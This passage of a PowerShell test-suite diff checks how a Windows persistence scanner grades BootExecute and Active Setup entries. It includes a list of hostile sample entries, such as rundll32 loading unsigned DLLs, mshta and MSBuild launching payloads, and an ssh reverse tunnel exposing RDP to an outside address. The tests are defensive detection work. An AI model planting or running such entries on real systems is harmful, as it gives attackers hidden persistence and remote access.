+        T 'a Microsoft-signed file reached by climbing out of System32 is a WARNING on the file it really is, and is not called an antivirus scanner' ($b.Sev -eq 'WARNING' -and ($b.Lines -join ' ') -cmatch 'runs C:\\ProgramData\\Acme\\native\.exe before Windows starts, as SYSTEM -- signed by Microsoft Windows, but it is not the disk check\. It does not sit in System32' -and ($b.Lines -join ' ') -cnotmatch 'Antivirus') ($b.Lines -join ' | ')
+        $b = BootOne 'autocheck "C:\Program Files\Acme\tool -x.exe" /x'
+        T 'a quoted BootExecute image is read whole: the unsigned file it names is CRITICAL' ($b.Sev -eq 'CRITICAL' -and ($b.Lines -join ' ') -cmatch 'runs C:\\Program Files\\Acme\\tool -x\.exe before Windows starts, as SYSTEM, and it is not validly signed') ($b.Lines -join ' | ')
+        $b = BootOne 'autocheck nohere'
+        T 'an image that is not on disk is a WARNING, never OK' ($b.Sev -eq 'WARNING' -and ($b.Lines -join ' ') -cmatch 'not on disk') ($b.Lines -join ' | ')
+        $b = BootOne 'autocheck slow'
+        T 'an image whose signature could not be verified is a WARNING, never OK or INFO' ($b.Sev -eq 'WARNING' -and ($b.Lines -join ' ') -cmatch "\[WARNING\] BootExecute entry 'autocheck slow' runs .*, and its signature could not be verified") ($b.Lines -join ' | ')
+        $b = BootOne 'autocheck locked'
+        T 'an image that could not be read is a WARNING, never OK or INFO' ($b.Sev -eq 'WARNING' -and ($b.Lines -join ' ') -cmatch "\[WARNING\] BootExecute entry 'autocheck locked' names .*, whose file could not be read") ($b.Lines -join ' | ')
+        foreach ($e in @('autocheck \\203.0.113.7\share\boot', 'autocheck \??\UNC\203.0.113.7\share\boot.exe', 'autocheck \Device\HarddiskVolume3\x.exe', 'autocheck \??\Z:\boot.exe')) {
+            $b = BootOne $e
+            T "a BootExecute image that is not a plain local file ('$e') is a WARNING and is not opened" ($b.Sev -eq 'WARNING' -and ($b.Lines -join ' ') -cmatch 'not a plain file on a local fixed drive -- not opened' -and @($b.Hits).Count -eq 0) ($b.Lines -join ' | ')
+        }
+        $b = BootOne ('autocheck autoch' + $K + ' *')
+        T 'a boot report that prints a character by its number explains the notation' (@($b.Lines | Where-Object { $_ -cmatch '^\[INFO\] A <U\+\.\.\.\.> in a line above is ONE character outside plain ASCII' }).Count -eq 1) ($b.Lines -join ' | ')
+        foreach ($e in @('""', 'autocheck', '" "')) {
+            $b = BootCase @{ BootExecute = @{ State = 'present'; Value = @($e); Kind = 'MultiString' } }
+            T "an entry that names no program ('$e') says so, and never 'runs  before Windows starts ... signed by .'" ($b.Sev -eq 'WARNING' -and ($b.Lines -join ' ') -cmatch 'names no program this check could read' -and ($b.Lines -join ' ') -cnotmatch 'signed by') ($b.Lines -join ' | ')
+        }
+        $b = BootCase @{ BootExecute = @{ State = 'present'; Value = 'autocheck autochk *'; Kind = 'String' }; SetupExecute = @{ State = 'present'; Value = @('autocheck evilnat'); Kind = 'MultiString' } }
+        T 'a sibling value (SetupExecute) is graded by the same rule; a REG_SZ BootExecute is read' ($b.Sev -eq 'CRITICAL' -and ($b.Lines -join ' ') -cmatch "SetupExecute entry 'autocheck evilnat'" -and ($b.Lines -join ' ') -cmatch '\[OK\] BootExecute: autocheck autochk \*') ($b.Lines -join ' | ')
+        foreach ($sib in @('Execute', 'S0InitialCommand', 'SetupExecuteNoPnpSync', 'BootExecuteNoPnpSync', 'PlatformExecute')) {
+            $b = BootOne 'evilnat' $sib
+            T "a program in $sib is graded: Session Manager reads that value too" ($b.Sev -eq 'CRITICAL' -and ($b.Lines -join ' ') -cmatch "\[CRITICAL\] $sib entry 'evilnat' runs" -and ($b.Lines -join ' ') -cnotmatch 'hold only') ($b.Lines -join ' | ')
+        }
+        $all = @{}; foreach ($n in $script:BootValues) { $all[$n] = @{ State = 'absent' } }
+        $all.BootExecute = @{ State = 'present'; Value = @('autocheck autochk *', ''); Kind = 'MultiString' }
+        $b = BootCase $all
+        T 'the stock machine: autochk only, siblings absent, an empty string in the list -- the all-clear, nothing raised' ($b.Sev -eq 'OK' -and $b.Gap -eq 'OK' -and ($b.Lines -join "`n") -cmatch "(?m)^\[OK\] BootExecute and its sibling values hold only Windows' own entries \(1 graded\)\.\z") ($b.Lines -join ' | ')
+        $b = BootCase @{ BootExecute = @{ State = 'present'; Value = [byte[]](97, 0, 98, 0, 99, 0, 0, 0); Kind = 'Binary' } }
+        T 'a BootExecute stored as bytes is ONE WARNING that it is not text, never a line per byte' ($b.Sev -eq 'WARNING' -and @($b.Lines).Count -eq 1 -and $b.Lines[0] -cmatch '^\[WARNING\] BootExecute entry is not text: the value is stored as Binary') ($b.Lines -join ' | ')
+        $before = $script:opened.Count
+        $b = BootOne ('autocheck ' + ('a' * 600))
+        T 'an over-long BootExecute entry is a WARNING, not parsed and not probed' ($b.Sev -eq 'WARNING' -and ($b.Lines -join ' ') -cmatch 'entry is 610 characters long -- not parsed' -and ($script:opened.Count - $before) -le 1) ($b.Lines -join ' | ')
+        $many = @('autocheck autochk *') * 70
+        $b = BootCase @{ BootExecute = @{ State = 'present'; Value = $many; Kind = 'MultiString' } }
+        T 'more BootExecute entries than any Windows holds: the first 64 are graded and the rest is said, never an all-clear' ($b.Sev -eq 'WARNING' -and ($b.Lines -join ' ') -cmatch 'entry list holds 70 entries; only the first 64 were graded' -and ($b.Lines -join ' ') -cnotmatch 'hold only') (($b.Lines | Select-Object -Last 2) -join ' | ')
+        $b = BootCase @{ BootExecute = @{ State = 'unreadable'; Error = 'SecurityException: Requested registry access is not allowed.' } }
+        T 'an unreadable Session Manager key is a raised gap, never the all-clear' ($b.Gap -eq 'WARNING' -and $b.Sev -eq 'OK' -and ($b.Lines -join ' ') -cmatch 'BootExecute check NOT performed' -and ($b.Lines -join ' ') -cnotmatch '\[OK\]') ($b.Lines -join ' | ')
+        $b = BootCase @{ BootExecute = @{ State = 'present'; Value = @('autocheck autochk *'); Kind = 'MultiString' }; SetupExecute = @{ State = 'unreadable'; Error = 'denied' } }
+        T 'a sibling value that could not be read is a gap, and the all-clear is not said over it' ($b.Gap -eq 'WARNING' -and ($b.Lines -join ' ') -cmatch 'SetupExecute check NOT performed' -and ($b.Lines -join ' ') -cnotmatch 'hold only') ($b.Lines -join ' | ')
+        $b = BootCase @{ BootExecute = @{ State = 'nokey' } }
+        T 'a missing Session Manager key is a gap (every Windows has it)' ($b.Gap -eq 'WARNING' -and ($b.Lines -join ' ') -cmatch 'NOT performed') ($b.Lines -join ' | ')
+        $b = BootCase @{ BootExecute = @{ State = 'absent' } }
+        T 'an absent BootExecute value is INFO, no gap, no finding -- and no all-clear over zero entries' ($b.Gap -eq 'OK' -and $b.Sev -eq 'OK' -and @($b.Lines).Count -eq 1 -and $b.Lines[0] -cmatch '^\[INFO\] BootExecute value absent') ($b.Lines -join ' | ')
+        $b = BootOne ("autocheck evil`nnat")
+        T 'a line break inside a BootExecute entry cannot start a report line of its own' (@($b.Lines | Where-Object { $_ -cmatch "[`r`n]" }).Count -eq 0) ($b.Lines -join ' | ')
+
+        # ---- Active Setup: the lines Windows, Edge and Chrome keep: [OK], on the file named ----
+        # MEASURED on the CI runner (2026-11-28): the first nine. RECALLED
+        # from Windows 10 and 11 desktops, not measured: the themeui, WinMail,
+        # ClearIconCache and iedkcs32 lines.
+        $known = @(
+            @('C:\Windows\System32\ie4uinit.exe -UserConfig', 'ie4uinit.exe'),
+            @('C:\Windows\system32\unregmp2.exe /FirstLogon', 'unregmp2.exe'),
+            @('%SystemRoot%\system32\unregmp2.exe /FirstLogon', 'unregmp2.exe'),
+            @('"C:\Windows\System32\rundll32.exe" "C:\Windows\System32\iesetup.dll",IEHardenAdmin', 'iesetup.dll'),
+            @('"C:\Windows\System32\rundll32.exe" "C:\Windows\System32\iesetup.dll",IEHardenUser', 'iesetup.dll'),
+            @('C:\Windows\System32\Rundll32.exe C:\Windows\System32\mscories.dll,Install', 'mscories.dll'),
+            @('C:\Windows\SysWOW64\Rundll32.exe C:\Windows\SysWOW64\mscories.dll,Install', 'mscories.dll'),
+            @('"C:\Program Files (x86)\Microsoft\Edge\Application\158.0.4370.33\Installer\setup.exe" --configure-user-settings --verbose-logging --system-level --msedge', 'setup.exe'),
+            @('"C:\Program Files\Google\Chrome\Application\158.0.8127.89\Installer\chrmstp.exe" --configure-user-settings --verbose-logging --system-level', 'chrmstp.exe'),
+            @('%SystemRoot%\system32\regsvr32.exe /s /n /i:/UserInstall %SystemRoot%\system32\themeui.dll', 'themeui.dll'),
+            @('"C:\Program Files\Windows Mail\WinMail.exe" OCInstallUserConfigOE', 'WinMail.exe'),
+            @('C:\Windows\system32\cmd.exe /D /C start C:\Windows\system32\ie4uinit.exe -ClearIconCache', 'ie4uinit.exe'),
+            @('"C:\Windows\System32\rundll32.exe" "C:\Windows\System32\iedkcs32.dll",BrandIEActiveSetup SIGNUP', 'iedkcs32.dll'),
+            @('C:\Windows\System32\rundll32.exe iesetup.dll,IEHardenUser', 'iesetup.dll'),
+            @('C:\WINDOWS\SYSTEM32\IE4UINIT.EXE -USERCONFIG', 'IE4UINIT.EXE'),
+            @('C:/Windows/System32/ie4uinit.exe -UserConfig', 'ie4uinit.exe'),
+            @('"C:\Windows\System32\ie4uinit.exe" -ClearIconCache -UserConfig', 'ie4uinit.exe'),
+            @("C:\Windows\System32\ie4uinit.exe`t-UserConfig", 'ie4uinit.exe'))
+        foreach ($bn in $known) {
+            foreach ($root in @('C:\Windows', 'C:\WINDOWS')) {
+                $v = StubCase $bn[0] '1' 'String' $root
+                $m = [regex]::Match($v.Line, "^\[OK\] Active Setup 'dz': (.+?) \(signed by [^)]+\) <- ")
+                T "Active Setup '$($bn[0])' reads [OK] on $($bn[1]) (Windows folder spelled $root)" ($v.Sev -eq 'OK' -and $v.Tier -eq 'known' -and $m.Success -and (Test-Same (Get-AsciiFold (Get-WinLeaf $m.Groups[1].Value)) (Get-AsciiFold $bn[1]))) $v.Line
+            }
+        }
+        # Validly signed all the way down and nothing that could carry a
+        # payload, but NOT a line on record: listed with what it loads, never
+        # raised and never called [OK].
+        $listed = @(
+            'C:\Windows\System32\rundll32.exe C:\Windows\System32\shell32.dll,Control_RunDLL', 'C:\Windows\System32\rundll32.exe shell32,Control_RunDLL',
+            'C:\Windows\System32\ie4uinit.exe -show', 'C:\Windows\System32\ie4uinit.exe', 'C:\Windows\System32\ie4uinit.exe -UserConfig -reinstall',
+            'C:\Windows\System32\regsvr32.exe /s shell32.dll', 'C:\Windows\System32\regsvr32.exe /s /n shell32.dll themeui.dll',
+            'C:\Windows\System32\rundll32.exe "C:\Program Files\Vendor\iesetup.dll",IEHardenUser', 'C:\Windows\System32\msiexec.exe /i "C:\Program Files\Vendor\signed.msi" /qn',
+            '"C:\Program Files\Google\Chrome\Application\158.0.8127.89\Installer\chrmstp.exe" --uninstall --system-level',
+            '"C:\Program Files (x86)\Microsoft\Edge\Application\158.0.4370.33\Installer\setup.exe" --uninstall --msedge --system-level --force-uninstall',
+            # the same known lines, but with the program named in a way that leaves more than one file it could mean
+            'rundll32 iesetup.dll,IEHardenUser', 'regsvr32.exe /s /n /i:U shell32.dll', 'ie4uinit.exe -UserConfig',
+            'C:\Program Files\Windows Mail\WinMail.exe OCInstallUserConfigOE',
+            # an entry point is matched letter for letter
+            'C:\Windows\System32\rundll32.exe C:\Windows\System32\iesetup.dll,iehardenuser',
+            # a known program whose built-in name could not be read; one written without its extension, or without its drive
+            'C:\Windows\SysWOW64\ie4uinit.exe -UserConfig', 'C:\Windows\System32\ie4uinit -UserConfig', '"\Windows\System32\ie4uinit.exe" -UserConfig',
+            '"C:\Program Files (x86)\Microsoft\Edge\Application\8.8.8.8\Installer\setup.exe" --configure-user-settings --verbose-logging --system-level --msedge',
+            # switches Windows 7 kept and Edge's older installers carried: not on record for Windows 10 and 11
+            'C:\Windows\System32\ie4uinit.exe -BaseSettings', 'C:\Windows\System32\ie4uinit.exe -UserIconConfig',
+            '"C:\Program Files (x86)\Microsoft\Edge\Application\158.0.4370.33\Installer\setup.exe" --configure-user-settings --verbose-logging --system-level --msedge --channel=stable',
+
+            'C:\Windows\System32\regsvr32.exe /s "C:\Program Files\Vendor\signed.dll" "C:\Program Files\Vendor\gone.dll"')
+        foreach ($un in $listed) {
+            $v = StubCase $un
+            T "a signed line that is not one Windows, Edge or Chrome keeps is INFO, listed and not cleared: '$un'" ($v.Sev -eq 'OK' -and $v.Tier -eq 'listed' -and $v.Line -cmatch "^\[INFO\] Active Setup 'dz' runs C:\\.+ \(signed by [^)]+\).* -- validly signed, but not a line this check has on record for Windows, Edge or Chrome: listed, not cleared\.") $v.Line
+        }
+        $v = StubCase 'C:\Windows\System32\regsvr32.exe /s "C:\Program Files\Vendor\signed.dll" "C:\Program Files\Vendor\gone.dll"'
+        T 'a DLL host handed one file that is there and one that is not never says "nothing runs"' ($v.Line -cnotmatch 'nothing runs' -and $v.Line -cmatch 'gone\.dll, which it also names, is not on disk') $v.Line
+        # Another vendor's validly signed program under Program Files, handed
+        # nothing but plain switches: listed with its signer.
+        foreach ($vn in @('"C:\Program Files\Vendor\app.exe" /cmd /install', '"C:\Program Files\Vendor\app.exe" --configure-user-settings --channel=stable', '"C:\Program Files\Vendor\app.exe"',
+                          'C:\Program Files\Vendor\app.exe /first', '"C:\Program Files\A  B\x.exe" /first', '"C:\Program Files\Vendor\app.exe" --enc utf8', '"C:\Program Files\Vendor\app.exe" /openurl', '"C:\Program Files\Vendor\app.exe" /lang en /mode:user -q',
+                          '"C:\Program Files\Acme\chrmstp.exe" --configure-user-settings', '"C:\Program Files\Google\Chrome\Application\9.9\Installer\chrmstp.exe" --configure-user-settings')) {
+            $v = StubCase $vn
+            T "another vendor's signed program with plain switches is INFO naming its signer, not raised and not [OK]: '$vn'" ($v.Sev -eq 'OK' -and $v.Tier -eq 'listed' -and $v.Line -cmatch "^\[INFO\] Active Setup 'dz' runs C:\\Program Files\\.+\.exe \(signed by [^)]+\), another vendor's program handed nothing but plain switches: .* <- ") $v.Line
+        }
+        $v = StubCase '"C:\Program Files\Vendor\app.exe" -N relay'
+        T 'a stated limit, pinned so it cannot change unnoticed: a word directly after a bare switch reads as its value, so a signed tool given "-N relay" is listed, not raised' ($v.Sev -eq 'OK' -and $v.Tier -eq 'listed') $v.Line
+        foreach ($ao in @('/UserInstall', 'U')) {
+            $v = StubCase $ao
+            T "the runner's argument-only StubPath '$ao' (Themes Setup / Windows Desktop Update) is INFO, not raised" ($v.Sev -eq 'OK' -and $v.Line -cmatch '^\[INFO\] .*names no program, only arguments \(.*\) -- nothing by that name') $v.Line
+        }
+        foreach ($st in @('"C:\Program Files\Old\gone.exe" /x', 'C:\Program Files\Old App\gone.exe /x', 'C:\Program Files\Old App\gone.exe -x',
+                          'C:\Program Files\Old App\gone.exe C:\ProgramData\Old\cfg.xml', 'C:\Program Files\Old App\gone.exe "first run"', 'C:\Windows\System32\gone.exe /UserInstall',
+                          'C:\PROGRAM FILES\OLD\GONE.EXE /x', 'C:\PROGRA~1\Old\gone.exe /x')) {
+            $v = StubCase $st
+            T "a program that is gone from an administrator-only folder is INFO (stale), never OK and never raised: '$st'" ($v.Sev -eq 'OK' -and $v.Tier -eq 'listed' -and $v.Line -cmatch '^\[INFO\] .*\\(?i:gone\.exe), which is not on disk -- a stale entry' -and $v.Line -cnotmatch 'names C:\\PROGRA~1') $v.Line
+        }
+        $v = StubCase 'C:\Windows\System32\regsvr32.exe /s C:\Windows\System32\gone.dll'
+        T 'a DLL host whose only DLL is gone from System32 is INFO (stale)' ($v.Sev -eq 'OK' -and $v.Line -cmatch '^\[INFO\] .*gone\.dll, which is not on disk -- a stale entry') $v.Line
+        foreach ($mc in @("C:\Windows\System32\msiexec.exe /fup $guid /qn", "msiexec.exe /fup $guid /qn", "MsiExec.exe /fu$guid", "msiexec.exe /i $guid /qn", "msiexec.exe /x $guid /qn", "msiexec.exe /fou $guid /qb!",
+                          "msiexec.exe /fu $guid /qn /l*v %TEMP%\repair.log", "msiexec.exe /fu $guid /qn /log `"C:\Users\Public\repair log.txt`"")) {
+            $v = StubCase $mc
+            T "msiexec by product code is INFO that says the package is not traced, never [OK]: '$mc'" ($v.Sev -eq 'OK' -and $v.Tier -eq 'listed' -and $v.Line -cmatch '^\[INFO\] .* runs msiexec\.exe on a package named by its product code .* is not traced by this check') $v.Line
+        }
+        $v = StubCase '"C:\PROGRA~1\Windows Mail\WinMail.exe" OCInstallUserConfigOE'
+        T 'a short (8.3) path is judged on the folder it really names' ($v.Sev -eq 'OK' -and $v.Tier -eq 'known' -and $v.Line -cmatch '^\[OK\] .*C:\\Program Files\\Windows Mail\\WinMail\.exe') $v.Line
+        $v = StubCase 'C:\Windows\SysWOW64\rundll32.exe C:\Windows\SysWOW64\iesetup.dll,IEHardenUser'
+        T "a known line whose DLL is signed under a name that only BEGINS with Microsoft is not Windows' own file: listed with that signer, never [OK]" ($v.Sev -eq 'OK' -and $v.Tier -eq 'listed' -and $v.Line -cmatch '^\[INFO\] .*handing it C:\\Windows\\SysWOW64\\iesetup\.dll \(signed by Microsoft Windows Hardware Compatibility Publisher\) -- validly signed, but not a line') $v.Line
+        $v = StubCase 'C:\Windows\System32\hwdriver.dll'
+        T 'a file signed under such a name is another vendor''s to this check, wherever it sits' ($v.Sev -eq 'OK' -and $v.Tier -eq 'listed' -and $v.Line -cmatch "\(signed by Microsoft Windows Hardware Compatibility Publisher\), another vendor's program") $v.Line
+
+        # ---- hostile lines: every one must be raised ----
+        # The retrospective's 17 (2026-11-28), of which the first version read
+        # [OK] or [INFO] for 11; the classes the review of the second
+        # version's final tree found; and those of the two reviews of the
+        # third.
+        $msTool = 'a Microsoft program this check knows no Active Setup use for'
+        $noAcct = 'something this check cannot account for'
+        $notPlain = 'not a plain file on a local fixed drive'
+        $app = '"C:\Program Files\Vendor\app.exe" '
+        $hostile = @(
+            @('C:\Windows\system32\cmd.exe /D /C start C:\Windows\System32\rundll32.exe C:\ProgramData\Acme\evil.dll,Run', 'hands rundll32\.exe a file that is not validly signed \(C:\\ProgramData\\Acme\\evil\.dll\)'),
+            @('cmd.exe /D /C start C:\Windows\System32\wscript.exe C:\ProgramData\Acme\x.vbs', 'script host'),
+            @('cmd.exe /D /C start C:\Windows\System32\cmd.exe /c C:\ProgramData\Acme\x.bat', 'script host'),
+            @('cmd.exe /D /C start C:\Windows\System32\mshta.exe C:\ProgramData\Acme\x.hta', 'script host'),
+            @('C:\Program Files\Common Files\Acme\cache.dat -k', 'runs C:\\Program Files\\Common Files\\Acme\\cache\.dat .* not validly signed'),
+            @('"C:\Program Files\Common Files\Acme\cache.dat" -k', 'not validly signed'),
+            @('pcalua.exe -a C:\ProgramData\Acme\evil.exe', "runs C:\\Windows\\System32\\pcalua\.exe, $msTool"),
+            @('explorer.exe C:\ProgramData\Acme\evil.exe', "runs C:\\Windows\\explorer\.exe, $msTool"),
+            @('msiexec.exe /i C:\ProgramData\Acme\x.msi /qn', 'hands msiexec\.exe a file that is not validly signed'),
+            @('forfiles.exe /p C:\Windows /m notepad.exe /c C:\ProgramData\Acme\evil.exe', "forfiles\.exe, $msTool"),
+            @('C:\Windows\System32\wbem\WMIC.exe process call create C:\ProgramData\Acme\evil.exe', "WMIC\.exe, $msTool"),
+            @('conhost.exe --headless C:\ProgramData\Acme\evil.exe', "conhost\.exe, $msTool"),
+            @('evil.payload /s', 'names a program without its folder'),
+            @('rundll32 C:\ProgramData\Acme\evil.dll,Run', 'hands rundll32\.exe a file that is not validly signed'),
+            @('mshta.exe C:\ProgramData\Acme\x.hta', 'script host'),
+            @('regsvr32.exe /s C:\ProgramData\Acme\evil.dll', 'hands regsvr32\.exe a file that is not validly signed'),
+            @('C:\ProgramData\Acme\evil.exe', 'runs C:\\ProgramData\\Acme\\evil\.exe .* not validly signed'),
+            # each host again behind `cmd /C start`, and what cmd finds by its own rules
+            @('cmd.exe /C start pcalua.exe -a C:\ProgramData\Acme\evil.exe', 'script host'),
+            @('cmd.exe /D /C start msiexec.exe /i C:\ProgramData\Acme\x.msi', 'script host'),
+            @('C:\Windows\System32\cmd.exe /D /C start C:\ProgramData\Acme\evil.exe', 'runs C:\\ProgramData\\Acme\\evil\.exe .* not validly signed'),
+            @('C:\Windows\System32\cmd.exe /D /C start C:\Windows\System32\cmd.exe /D /C start C:\Windows\System32\ie4uinit.exe', 'script host'),
+            @('C:\Windows\System32\cmd.exe /C start "" C:\Windows\System32\ie4uinit.exe', 'script host'),
+            @('C:\Windows\System32\cmd.exe /D /C start /min C:\Windows\System32\ie4uinit.exe', 'script host'),
+            @('C:\Windows\system32\cmd.exe /D /C start C:\Windows\system32\ie4uinit.exe -ClearIconCache & C:\ProgramData\Acme\evil.exe', 'script host'),
+            @('C:\Windows\system32\cmd.exe /D /C start C:\Windows\system32\ie4uinit.exe -ClearIconCache (x)', 'script host'),
+            @('C:\Windows\System32\cmd.exe /D /C start %NOSUCHVAR_DZ%\x.exe', 'script host'),
+            @('C:\Windows\System32\cmd.exe /D /C start C:\Windows\System32\run', 'script host'),
+            @('C:\Windows\System32\cmd.exe /D /C start updater', 'script host'),
+            @('C:\Windows\System32\cmd.exe /D /C start dzproto:', 'script host'),
+            @('C:\Windows\System32\cmd.exe /D /C start ie4uinit -ClearIconCache', 'script host'),
+            @('C:\Windows\System32\cmd.exe /D /C start C:\Windows\System32\gone.exe -x', 'script host'),
+            @('cmd.exe /D /C start C:\Windows\System32\ie4uinit.exe -ClearIconCache', 'script host'),
+            # without /D cmd first runs whatever its AutoRun value holds: only the exact shape is graded as the program it starts
+            @('C:\Windows\System32\cmd.exe /C start C:\Windows\System32\ie4uinit.exe -ClearIconCache', 'script host'),
+            @('C:\Windows\System32\cmd.exe /D /V:ON /C start C:\Windows\System32\ie4uinit.exe -ClearIconCache', 'script host'),
+            @('C:\ProgramData\Acme\cmd.exe /D /C start C:\Windows\System32\ie4uinit.exe -UserConfig', 'script host'),
+            @('"C:\Program Files\Acme\helper.exe" /D /C start C:\Windows\System32\ie4uinit.exe -UserConfig', "which is Microsoft's cmd\.exe under another name"),
+            @('cmd.exe /c C:\ProgramData\Vendor\setup.cmd', 'script host.*cmd\.exe /c C:\\ProgramData\\Vendor\\setup\.cmd'),
+            @('C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe -NoProfile -File C:\ProgramData\Acme\x.ps1', 'script host'),
+            @('C:\ProgramData\Vendor\agent.exe /user', 'not validly signed \(NotSigned\)'),
+            @('"C:\Program Files\Vendor\locked.exe"', 'names C:\\Program Files\\Vendor\\locked\.exe, whose file could not be read'),
+            @('"C:\Program Files\Vendor\slow.exe" /x', 'runs C:\\Program Files\\Vendor\\slow\.exe .*, and its signature could not be verified'),
+            # a DLL host is [OK] only for a known call; anything after an entry point is handed to it
+            @('C:\Windows\System32\rundll32.exe', "$noAcct \(no DLL\)"),
+            @('"C:\Windows\System32\rundll32.exe" "C:\Windows\System32\shell32.dll",Control_RunDLL C:\ProgramData\Acme\x.cpl', "$noAcct \(C:\\ProgramData\\Acme\\x\.cpl\)"),
+            @('rundll32.exe C:\Windows\System32\shell32.dll,Control_RunDLL C:\ProgramData\Vendor\later.cpl', $noAcct),
+            @('rundll32.exe advpack.dll,LaunchINFSection C:\ProgramData\Acme\evil.inf,DefaultInstall', $noAcct),
+            @('rundll32.exe nosuch.dll,Entry', 'names nosuch\.dll for rundll32\.exe without its folder'),
+            @('rundll32.exe pcwutl.dll,LaunchApplication powershell.exe', "$noAcct \(powershell\.exe\)"),
+            @('rundll32.exe pcwutl.dll,LaunchApplication C:\Windows\System32\OpenSSH\ssh.exe', "$noAcct \(C:\\Windows\\System32\\OpenSSH\\ssh\.exe\)"),
+            @('rundll32.exe advpack.dll,RegisterOCX "ssh.exe -N -R 2222:localhost:3389 user@203.0.113.7"', $noAcct),
+            @('rundll32.exe pcwutl.dll,LaunchApplication calc', "$noAcct \(calc\)"),
+            @("rundll32.exe -sta $guid", $noAcct),
+            @('rundll32.exe shell32.dll Control_RunDLL', $noAcct),
+            @('rundll32.exe shell32.dll,#61', $noAcct),
+            @('rundll32.exe C:\Program Files\Acme\evil.dll,Run', $noAcct),
+            @('"C:\Windows\System32\rundll32.exe" "C:\Windows\System32\iedkcs32.dll",BrandIEActiveSetup SIGNUP C:\ProgramData\Acme\evil.exe', $noAcct),
+            @('"C:\Windows\System32\rundll32.exe" "C:\Windows\System32\iedkcs32.dll",BrandIEActiveSetup signup', $noAcct),
+            @(('"C:\Windows\System32\rundll32.exe" "C:\Windows\System32\iedkcs32.dll",BrandIEActiveSetup SIG' + $SHY + 'NUP'), $noAcct),
+            @('"C:\Windows\System32\rundll32.exe" "C:\Windows\System32\iesetup.dll",BrandIEActiveSetup SIGNUP', $noAcct),
+            @('C:\Windows\System32\rundll32.exe "C:\Program Files\Vendor\iedkcs32.dll",BrandIEActiveSetup SIGNUP', "$noAcct \(text or a value handed to C:\\Program Files\\Vendor\\iedkcs32\.dll"),
+            @('"C:\Windows\SysWOW64\rundll32.exe" "C:\Windows\SysWOW64\iedkcs32.dll",BrandIEActiveSetup SIGNUP', "$noAcct \(text or a value handed to C:\\Windows\\SysWOW64\\iedkcs32\.dll, which is not Windows' own file of that name"),
+            @('C:\Windows\System32\rundll32.exe C:\ProgramData\Vendor\later.dll,Run', 'a file that is not there \(C:\\ProgramData\\Vendor\\later\.dll\)'),
+            @('C:\Windows\System32\rundll32.exe "C:\Program Files\Acme\lib",Run', 'not validly signed \(C:\\Program Files\\Acme\\lib\.dll\)'),
+            @('C:\Windows\System32\rundll32.exe "C:\Program Files\Vendor\locked.dll",Run', 'a file that could not be read \(C:\\Program Files\\Vendor\\locked\.dll'),
+            @('C:\Windows\System32\rundll32.exe "C:\Program Files\Vendor\dir.dll",Run', 'a folder where a file belongs \(C:\\Program Files\\Vendor\\dir\.dll\)'),
+            @('C:\Windows\System32\rundll32.exe "C:\Program Files\LinkDir\x.dll",Run', "$notPlain, or that runs through a link"),
+            @('C:\Windows\System32\rundll32.exe "C:\Program Files\Acme\helper.dll",DllRegisterServer', "which is Microsoft's scrobj\.dll under another name"),
+            @(('rundll32.exe ie' + $SHY + 'setup.dll,IEHardenUser'), 'hands rundll32\.exe a file \(signed by Example Vendor Ltd\) in a folder a standard user may be able to write to \(C:\\Windows\\System32\\ie<U\+00AD>setup\.dll\)'),
+            # a Microsoft program is [OK] only as the program its place and name say
+            @('pcalua.exe -a C:\Windows\System32\cmd.exe', "pcalua\.exe, $msTool"),
+            @('forfiles.exe /p C:\Windows /m notepad.exe', "forfiles\.exe, $msTool"),
+            @('C:\Windows\System32\OpenSSH\ssh.exe -N -R 2222:localhost:3389 user@203.0.113.7', "runs C:\\Windows\\System32\\OpenSSH\\ssh\.exe, $msTool"),
+            @('"C:\Program Files\OpenSSH\ssh.exe" -N -R 2222:localhost:3389 user@203.0.113.7', "runs C:\\Program Files\\OpenSSH\\ssh\.exe, $msTool"),
+            @('reg.exe add HKCU\Software\Example /v Flag /d 1 /f', "runs C:\\Windows\\System32\\reg\.exe, $msTool"),
+            @('reg.exe import C:\ProgramData\Vendor\cfg.xml', "reg\.exe, $msTool"),
+            @('xcopy.exe "C:\Program Files\Vendor\Defaults" "C:\Users\victim\AppData\Roaming\Vendor" /E /I /Y', "runs C:\\Windows\\System32\\xcopy\.exe, $msTool"),
+            @('"C:\Program Files\Internet Explorer\iexplore.exe" -private', "iexplore\.exe, $msTool"),
+            @('C:\Windows\Microsoft.NET\Framework64\v4.0.30319\MSBuild.exe C:\ProgramData\Acme\evil.xml', "MSBuild\.exe, $msTool"),
+            @('"D:\Program Files\Microsoft Office\root\Office16\OUTLOOK.EXE" /recycle', "OUTLOOK\.EXE, $msTool"),
+            @('C:\ProgramData\Acme\ie4uinit.exe -BaseSettings', "runs C:\\ProgramData\\Acme\\ie4uinit\.exe, $msTool.* a folder a standard user may be able to write to"),
+            @('C:\Windows\System32\wbem\ie4uinit.exe -UserConfig', "runs C:\\Windows\\System32\\wbem\\ie4uinit\.exe, $msTool"),
+            @('"C:\Program Files\Acme\vcmd.exe" /x', 'runs a script host'),
+            @('"" C:\ProgramData\Acme\evil.exe', 'names no file this check could resolve'),
+            @('C:\PROGRA~3\Vendor\gone.exe /x', 'names C:\\ProgramData\\Vendor\\gone\.exe, which is not on disk, in a folder a standard user may be able to write to'),
+            @(('C:\Windows\Trac' + [char]0x0131 + 'ng\gone.exe'), 'which is not on disk, in a folder a standard user may be able to write to'),
+            @('C:\Windows\System32\cmd.exe /D /C start C:\ProgramData\Acme\noext2', 'script host'),
+            @('C:\Windows\Tasks\notepad.exe', "runs C:\\Windows\\Tasks\\notepad\.exe, $msTool.* It sits in a folder a standard user may be able to write to"),
+            @('"C:\Program Files\Acme\ie4uinit.exe" -BaseSettings', "runs C:\\Program Files\\Acme\\ie4uinit\.exe, $msTool"),
+            @('"C:\Program Files\Acme\Tools\setup.exe" --configure-user-settings --system-level', "runs C:\\Program Files\\Acme\\Tools\\setup\.exe, $msTool"),
+            @('"C:\Program Files\Acme\WinMail.exe" OCInstallUserConfigOE', "runs C:\\Program Files\\Acme\\WinMail\.exe, $msTool"),
+            @('C:\Windows\Help\unregmp2.exe /FirstLogon', "runs C:\\Windows\\Help\\unregmp2\.exe, $msTool"),
+            @('"C:\Program Files\Acme\helper.exe" /c echo hi', "which is Microsoft's cmd\.exe under another name"),
+            @('C:\Windows\SysWOW64\unregmp2.exe -a calc', "which is Microsoft's pcalua\.exe under another name"),
+            @('"C:\Program Files (x86)\Microsoft\Edge\Application\9.9.9.9\Installer\setup.exe" --configure-user-settings --verbose-logging --system-level --msedge', "which is Microsoft's mpcmdrun\.exe under another name"),
